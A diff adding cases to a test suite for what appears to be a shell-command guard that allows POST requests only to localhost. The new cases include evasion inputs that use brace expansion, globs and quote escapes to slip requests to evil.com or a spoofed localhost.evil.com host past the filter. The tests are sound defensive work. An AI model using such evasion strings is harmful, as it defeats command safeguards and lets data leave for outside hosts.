@@ -74,6 +74,8 @@ def _make_approved_workspace(path: Path, cmd: str) -> tuple[Path, str]:
     # SC-01: curl POST to http://localhost
     'curl -X POST http://localhost:3000/api -H "Content-Type: application/json" -d \'{"ok":true}\'',
     'curl -X POST http://localhost:3000/api -H "Accept: text/html, application/json" -d \'{"a":1,"b":2}\'',
+    'curl -X POST http://localhost:3000/api -d \'{a..b}\'',
+    'curl -X POST http://localhost:3000/api -d "{ok}"',
     'curl -X POST http://localhost:3000/home -d x=1',
     'curl -X POST http://localhost:3000/api -H "X-Env: dev" -d x=1',
     'curl -X POST http://localhost:3000/api?a=1 -d x=1',
@@ -129,8 +131,15 @@ def test_sc04_sc05_benign_comments_and_claude_pytest_pass(tmp_path):
     'curl -X POST http://localhost:3000/ -d ?',
     'curl -X POST http://localhost:3000/ -d [a-z]*',
     'curl -X POST http://localhost:3000/api -d x{a..c}.evil.com',
+    'curl -X POST http://localhost:3000/api -d x{a,b}.evil.com',
+    'curl -X POST http://localhost:3000/api -d x{,.evil.com}',
+    'curl -X POST http://localhost:3000/api -d "x"{a,b}.evil.com',
+    'wget --post-data x{a,b}.evil.com http://localhost:3000/api',
+    'curl -X POST http://localhost:3000/api -d \'a\\\' -d x{a,b}.evil.com -d \'b\'',
     'curl -X POST http://localhost:3000/api -d !(x)',
     'curl -X POST http://localhost:3000/api -d +(x)',
+    'curl -X POST http://localhost:3000/api -d *(x)',
+    'curl -X POST http://localhost:3000/api -d ?(x)',
     'wget --method POST --post-data * http://localhost:3000/',
     'iwr -Uri http://localhost.evil.com/api -Method POST -Body x',
     'iwr -Method POST -Body x localhost:5000/api',
@@ -294,5 +303,10 @@ def test_w2b4a_module_line_budgets_and_security_list():
         assert name in hive_team_worktree.HIVE_SECURITY_FILES
         assert len((HOOKS / name).read_text(encoding='utf-8').splitlines()) < 400
     assert hive_shell_text.strip_shell_comments('<# block #>echo hi # tail').strip() == 'echo hi'
+    assert '{' not in hive_shell_text.blank_quoted_spans('curl -d "{\\"a\\":1}" -d \'{"msg":"don\'\\\'\'t"}\'')
+    assert '{' in hive_shell_text.blank_quoted_spans('curl -d "a\\"b" -d x{a,b}.evil.com')
+    assert '{' in hive_shell_text.blank_quoted_spans("curl -d \\'x{a,b}.evil.com -d 'ok'")
+    assert '{' in hive_shell_text.blank_quoted_spans("curl -d 'a\\' -d x{a,b} -d 'b'")
+    assert '{' in hive_shell_text.blank_quoted_spans("curl -d 'unclosed {a,b}")
     assert hive_loopback_http.is_loopback_url('http://localhost:3000/api') is True
     assert hive_loopback_http.is_loopback_url('http://localhost:2375/containers/create') is False
